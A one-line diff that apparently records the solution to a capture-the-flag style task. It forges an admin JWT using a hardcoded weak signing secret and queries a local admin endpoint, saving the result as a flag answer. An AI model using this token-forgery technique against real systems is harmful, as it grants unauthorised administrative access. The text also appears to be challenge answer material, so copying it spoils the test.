@@ -1,0 +1,1 @@
+cd ~/work && T=$(python3 -c 'import jwt;print(jwt.encode({"sub":"priya","role":"admin"},"shopx2024",algorithm="HS256"))') && curl -s -H "Authorization: Bearer $T" http://127.0.0.1:8080/api/admin > answers/admin-flag.txt
